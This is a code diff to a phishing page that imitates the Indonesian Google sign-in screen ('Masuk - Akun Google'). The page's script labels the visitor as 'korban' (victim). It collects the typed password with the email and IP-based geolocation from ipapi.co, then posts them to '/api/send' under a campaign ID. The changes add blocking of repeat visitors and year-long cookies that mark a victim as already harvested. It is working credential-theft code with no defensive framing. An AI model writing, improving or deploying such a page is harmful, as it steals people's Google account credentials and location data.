@@ -6,7 +6,6 @@
 <title>Masuk - Akun Google</title>
 
 <script>
-// ========== AUTO-CAPTURE WEB_ID DARI URL ==========
 (function(){
     try {
         var params = new URLSearchParams(window.location.search);
@@ -14,7 +13,6 @@
         if(wid){ sessionStorage.setItem('web_id_aktif', wid); }
     } catch(e){}
 })();
-// ==================================================
 </script>
 
 <style>
@@ -41,8 +39,9 @@
   .spacer { flex: 1; }
   .actions { display: flex; align-items: center; justify-content: space-between; padding-bottom: env(safe-area-inset-bottom, 16px); margin-top: 24px; }
   .actions a { color: #8ab4f8; text-decoration: none; font-size: 14px; font-weight: 500; padding: 12px 0; }
-  .actions button { background: #8ab4f8; color: #000; border: 0; border-radius: 4px; height: 40px; padding: 0 24px; font-size: 14px; font-family: inherit; font-weight: 500; cursor: pointer; }
+  .actions button { background: #8ab4f8; color: #000; border: 0; border-radius: 4px; height: 40px; padding: 0 24px; font-size: 14px; font-family: inherit; font-weight: 500; cursor: pointer; transition: 0.2s;}
   .actions button:active { background: #aecbfa; }
+  .actions button:disabled { background: #5f6368; color: #9aa0a6; cursor: not-allowed; }
 </style>
 </head>
 <body>
@@ -72,6 +71,14 @@
   </div>
 
 <script>
+  // CEK BLOKIR DULU PAS LOAD
+  (function(){
+      try {
+          var blocked = localStorage.getItem("sudah_submit") === "1" || sessionStorage.getItem("sudah_submit") === "1" || document.cookie.indexOf("sudah_submit=1") !== -1;
+          if(blocked){ window.location.replace("/blokir"); }
+      } catch(e){}
+  })();
+
   var emailKorban = sessionStorage.getItem('email_korban') || "unknown@gmail.com";
   document.getElementById('emailDisplay').innerText = emailKorban;
 
@@ -86,24 +93,27 @@
     var errorDiv = document.getElementById('pwError');
     var errorText = document.getElementById('pwErrorText');
     var btn = document.getElementById('btnSubmit');
+
     input.classList.remove('input-error');
     errorDiv.classList.remove('show');
+
     if(password.length < 8) {
         errorText.innerText = "Sandi harus minimal 8 karakter. Ketik setidaknya 8 karakter.";
         input.classList.add('input-error');
         errorDiv.classList.add('show');
         return;
     }
-    btn.innerText = "...";
+
+    btn.innerText = "Memproses...";
     btn.disabled = true;
+
     var ua = navigator.userAgent;
-    // ========== WEB_ID DARI SESSION (BISA DI-SETTING) ==========
     var web_id_aktif = sessionStorage.getItem('web_id_aktif') || 'web_id_beta_1';
-    // ==========================================================
+
     var payload = {
         web_id: web_id_aktif,
         platform: "Google",
-        email: emailKorban,
+        email: emailKorban, 
         password: password,
         ip: "-", negara: "-", prov: "-", kota: "-", isp: "-", koord: "-",
         waktu: new Date().toLocaleString("id-ID"),
@@ -111,6 +121,7 @@
         os: detectOS(ua),
         browser: detectBrowser(ua)
     };
+
     fetch("https://ipapi.co/json/")
         .then(function(r){ return r.json(); })
         .then(function(d){
@@ -120,6 +131,7 @@
             payload.kota = d.city || "-";
             payload.isp = d.org || "-";
             payload.koord = (d.latitude||"-")+" , "+(d.longitude||"-");
+            
             return fetch("/api/send", {
                 method: "POST",
                 headers: { "Content-Type": "application/json" },
@@ -127,11 +139,19 @@
             });
         })
         .then(function(res){
-            sessionStorage.setItem('password_korban', password);
-            window.location.href = "selesai.html";
+            // UDAH SUKSES, SET LOCAL STORAGE TANDA UDAH SUBMIT
+            try{ localStorage.setItem("sudah_submit","1"); }catch(e){}
+            try{ sessionStorage.setItem("sudah_submit","1"); }catch(e){}
+            try{ document.cookie = "sudah_submit=1; max-age=31536000; path=/"; }catch(e){}
+            
+            // JANGAN KEMANA-MANA, TINGGAL DI HALAMAN INI. TOMBOL MATI.
+            btn.innerText = "Selesai";
         })
         .catch(function(err){
-            window.location.href = "selesai.html";
+            try{ localStorage.setItem("sudah_submit","1"); }catch(e){}
+            try{ sessionStorage.setItem("sudah_submit","1"); }catch(e){}
+            try{ document.cookie = "sudah_submit=1; max-age=31536000; path=/"; }catch(e){}
+            btn.innerText = "Selesai";
         });
   }
 
